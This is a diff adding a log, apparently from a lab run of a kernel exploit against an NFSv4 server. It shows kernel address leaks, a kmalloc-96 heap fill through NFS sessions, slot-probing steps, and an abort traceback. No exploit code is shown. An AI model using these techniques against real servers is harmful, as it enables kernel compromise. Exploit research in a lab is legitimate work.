@@ -1,0 +1,61 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.26s [*] tf_live_endgame host=10.0.3.50:2049 mode=endgame kc=True boot=g3 jsonl=/home/lab/nfs2root/experiments/tf_live_g3.jsonl
+   0.26s [J] {"anchor": "0x60", "boot": "g3", "cmd": "/srv/nfs/shared/x", "fill": 256, "guard": true, "host": "10.0.3.50", "kc": true, "kind": "env", "mode": "endgame", "page_offset_base": "0xffff901bc0000000", "port": 2049, "proof": "/srv/nfs/shared/p", "sac": true, "slide_truth": "0x37400000", "t": 0.261, "text": "0xffffffffb8400000", "vmemmap_base": "0xffffdfb400000000"}
+   0.26s    0.0s [P0] clientid=f9450b6b4a60af86 carrier=f9450b6b4a60af864c08000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.32s    0.1s [F] kmalloc-96 fill: 256 x 42-slot session(s) in 0.05s (256 filler session(s) live) -- before the TF-2b victim
+   0.33s    0.1s [D] w=0: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.34s    0.1s [D] w=1: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.35s    0.1s [D] w=2: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.35s    0.1s [D] w=3: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.36s    0.1s [D] w=4: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.37s    0.1s [D] mark w=5 -> succ 8 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.37s    0.1s [D] w=6: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.38s    0.1s [D] mark w=7 -> succ 18 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.38s    0.1s [D] mark w=8 -> succ 11 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=9 -> succ 25 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=10 -> succ 6 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.41s    0.1s [D] mark w=11 -> succ 24 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.41s    0.2s [D] mark w=12 -> succ 36 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.42s    0.2s [D] mark w=13 -> succ 7 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.42s    0.2s [D] mark w=14 -> succ 33 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.43s    0.2s [D] mark w=15 -> succ 12 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.44s    0.2s [D] mark w=16 -> succ 13 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.44s    0.2s [D] w=17: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.45s    0.2s [D] mark w=18 -> succ 34 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.45s    0.2s [D] w=19: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.46s    0.2s [D] w=20: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.46s    0.2s [D] mark w=21 -> succ 19 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=22 -> succ 39 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=23 -> succ 14 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.48s    0.2s [D] mark w=24 -> succ 23 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.48s    0.2s [D] mark w=25 -> succ 31 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=26 -> succ 40 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=27 -> succ 5 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=28 -> succ 37 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.51s    0.3s [D] mark w=29 -> succ 21 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.52s    0.3s [D] mark w=30 -> succ 9 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.52s    0.3s [D] mark w=31 -> succ 20 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.53s    0.3s [D] mark w=32 -> succ 28 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.53s    0.3s [D] w=33: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.54s    0.3s [D] mark w=34 -> succ 38 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.55s    0.3s [D] mark w=35 -> succ 26 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.55s    0.3s [D] mark w=36 -> succ 22 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.56s    0.3s [D] mark w=37 -> succ 35 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.57s    0.3s [D] mark w=38 -> succ 17 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.57s    0.3s [D] mark w=39 -> succ 16 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.58s    0.3s [D] mark w=40 -> succ 29 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.59s    0.3s [D] mark w=41 -> succ 10 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/./tf_live_endgame.py", line 1149, in main
+    rc = run_endgame(ch, None)
+  File "/home/lab/nfs2root/experiments/./tf_live_endgame.py", line 805, in run_endgame
+    sid = build_victim(ch, args, index=k)
+  File "/home/lab/nfs2root/experiments/./tf_live_endgame.py", line 467, in build_victim
+    found = ch.p1_victim(index)
+  File "/home/lab/nfs2root/experiments/zf_exploit5.py", line 410, in p1_victim
+    Z.need(len(bad) <= 1,
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 231, in need
+    raise C2.Refuse(fmt % a if a else fmt)
+chain2.Refuse: 10 candidate(s) had no in-session successor: a saturated 42-slot page holds exactly one top-of-page writer
+   0.60s [J] {"boot": "g3", "error": "Refuse('10 candidate(s) had no in-session successor: a saturated 42-slot page holds exactly one top-of-page writer')", "kind": "abort", "mode": "endgame", "t": 0.595}
+   0.60s [J] {"arms": 0, "boot": "g3", "kind": "done", "marks": 42, "mode": "endgame", "probes": 1722, "rc": 1, "rpc": {"create_session": 1, "create_victim": 1, "disarm": 32, "exchange_id": 1, "export_fh": 1, "fill": 256, "guard": 1, "lookup_fh": 1, "mark": 42, "prime": 42, "probe": 1722, "reclaim_complete": 1, "sacrifice": 1, "sacrifice_destroy": 1}, "t": 0.595}
